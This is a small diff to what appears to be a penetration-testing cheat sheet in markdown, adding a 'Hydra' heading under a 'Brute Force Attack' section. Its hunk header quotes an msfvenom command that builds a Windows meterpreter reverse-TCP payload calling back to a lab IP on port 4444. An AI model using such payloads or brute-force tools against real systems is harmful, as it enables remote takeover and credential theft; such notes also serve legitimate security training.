@@ -309,6 +309,8 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.142.128 LPORT=4444
 
 ## Brute Force Attack ##
 
+## 1. Hydra ##
+
 ## 1. Basic Command Syntax ##
 
 ```bash
